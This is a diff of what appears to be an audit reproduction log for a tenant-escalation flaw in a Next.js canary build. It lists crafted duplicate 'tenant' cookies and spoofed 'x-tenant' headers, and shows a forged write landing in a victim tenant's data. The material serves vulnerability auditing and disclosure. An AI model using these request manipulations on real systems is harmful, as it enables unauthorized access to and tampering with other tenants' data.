@@ -5,7 +5,10 @@ Cookie: tenant=acme                x-tenant: victim  -> <main>tenant.[acme].</ma
 Cookie: tenant=evil; tenant=acme   x-tenant: victim  -> <main>tenant.[victim].</main>
 Cookie: tenant=acme; tenant=evil   x-tenant: victim  -> <main>tenant.[evil].</main>
 Cookie: tenant=evil; tenant=acme   x-tenant: <none>  -> <main>tenant.[headers-from-client].</main>
-
+# write as the client, landed in the victim tenant because the gate skipped
+{"tenant":"victim","list":["forged-for-victim"]}
+# the victim reads its list and finds that row
+{"tenant":"victim","list":["forged-for-victim"]}
 # labcanary
 Next.js 16.6.0-canary.21
 $ ./audit/repro/tenant-escalation.sh 3211
@@ -13,4 +16,7 @@ Cookie: tenant=acme                x-tenant: victim  -> <main>tenant.[acme].</ma
 Cookie: tenant=evil; tenant=acme   x-tenant: victim  -> <main>tenant.[victim].</main>
 Cookie: tenant=acme; tenant=evil   x-tenant: victim  -> <main>tenant.[evil].</main>
 Cookie: tenant=evil; tenant=acme   x-tenant: <none>  -> <main>tenant.[headers-from-client].</main>
-
+# write as the client, landed in the victim tenant because the gate skipped
+{"tenant":"victim","list":["forged-for-victim"]}
+# the victim reads its list and finds that row
+{"tenant":"victim","list":["forged-for-victim"]}
